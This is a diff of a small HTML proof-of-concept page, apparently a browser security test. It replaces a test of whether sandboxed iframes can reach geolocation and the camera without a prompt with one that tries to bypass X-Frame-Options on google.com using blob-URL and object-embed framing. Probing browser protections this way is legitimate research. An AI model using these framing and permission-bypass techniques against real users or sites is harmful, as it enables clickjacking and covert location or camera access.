@@ -1,108 +1,18 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="utf-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Sandbox Bypass Test</title>
-  <style>
-    body {
-      font-family: system-ui, sans-serif;
-      background: #111318;
-      color: #f3f4f6;
-      padding: 16px;
-      margin: 0;
-    }
-    button {
-      padding: 10px 14px;
-      font-size: 14px;
-      cursor: pointer;
-    }
-    pre {
-      background: #1b1f27;
-      padding: 12px;
-      border-radius: 6px;
-      white-space: pre-wrap;
-      overflow-wrap: anywhere;
-    }
-    iframe {
-      width: 240px;
-      height: 120px;
-      border: 1px dashed #4b5563;
-      margin-top: 10px;
-      display: block;
-    }
-  </style>
-</head>
-<body>
-  <button id="btn" type="button">Sandbox iframe geo + camera</button>
-  <pre id="o"></pre>
-
-  <script>
-    const o = document.getElementById('o');
-    const btn = document.getElementById('btn');
-
-    function log(msg) {
-      o.textContent += msg + '\n';
-    }
-
-    window.addEventListener('message', (e) => {
-      const d = e.data;
-      if (!d || typeof d !== 'object') return;
-
-      if (d.geo !== undefined) {
-        log(d.geo ? '!! GEO BYPASS: ' + d.lat : 'geo blocked: ' + d.err);
-      }
-      if (d.cam !== undefined) {
-        log(d.cam ? '!! CAMERA BYPASS tanpa prompt' : 'cam blocked: ' + d.err);
-      }
-    });
-
-    function run() {
-      // Bersihkan iframe uji sebelumnya jika menekan tombol lagi
-      document.querySelectorAll('iframe.test-frame').forEach((el) => el.remove());
-
-      // 1. Sandboxed srcdoc iframe -> Geolocation
-      const f = document.createElement('iframe');
-      f.className = 'test-frame';
-      f.sandbox = 'allow-scripts';
-      f.srcdoc = [
-        '<script>',
-        'navigator.geolocation.getCurrentPosition(',
-        '  p => parent.postMessage({ geo: true, lat: p.coords.latitude }, "*"),',
-        '  e => parent.postMessage({ geo: false, err: e.name + ": " + e.message }, "*"),',
-        '  { timeout: 5000 }',
-        ');',
-        '<\/script>'
-      ].join('');
-      document.body.appendChild(f);
-
-      // 2. Sandboxed Blob iframe -> Camera (getUserMedia)
-      const h = [
-        '<script>',
-        '(async () => {',
-        '  try {',
-        '    const s = await navigator.mediaDevices.getUserMedia({ video: true });',
-        '    parent.postMessage({ cam: true }, "*");',
-        '    s.getTracks().forEach(t => t.stop());',
-        '  } catch (e) {',
-        '    parent.postMessage({ cam: false, err: (e && e.name ? e.name + ": " + e.message : String(e)) }, "*");',
-        '  }',
-        '})();',
-        '<\/script>'
-      ].join('');
-
-      const blobUrl = URL.createObjectURL(new Blob([h], { type: 'text/html' }));
-      const f2 = document.createElement('iframe');
-      f2.className = 'test-frame';
-      f2.sandbox = 'allow-scripts';
-      f2.src = blobUrl;
-      f2.onload = () => URL.revokeObjectURL(blobUrl);
-      document.body.appendChild(f2);
-
-      log('testing...');
-    }
-
-    btn.addEventListener('click', run);
-  </script>
-</body>
-</html>
+<!DOCTYPE html><html><head><meta charset="utf-8"></head><body>
+<button onclick="run()">XFO bypass</button><pre id="o"></pre>
+<script>
+function run(){
+  const o=document.getElementById('o');
+  window.addEventListener('message',e=>{if(e.data==='xfo-loaded')o.textContent+='!! blob intermediary loaded target\n'});
+  // direct
+  const f1=document.createElement('iframe');f1.src='https://google.com';f1.style.cssText='width:600px;height:200px';
+  f1.onload=()=>o.textContent+='direct iframe loaded (cek content)\n';document.body.appendChild(f1);
+  // blob intermediary
+  const h='<iframe src="https://google.com" style="width:100%;height:100%;border:none"></iframe><script>document.querySelector("iframe").onload=()=>parent.postMessage("xfo-loaded","*")<\/script>';
+  const f2=document.createElement('iframe');f2.src=URL.createObjectURL(new Blob([h],{type:'text/html'}));f2.style.cssText='width:600px;height:200px';document.body.appendChild(f2);
+  // object embed
+  const ob=document.createElement('object');ob.data='https://google.com';ob.type='text/html';ob.style.cssText='width:600px;height:200px';
+  ob.onload=()=>o.textContent+='!! object embed loaded\n';document.body.appendChild(ob);
+  o.textContent+='testing XFO bypass...\n';
+}
+</script></body></html>
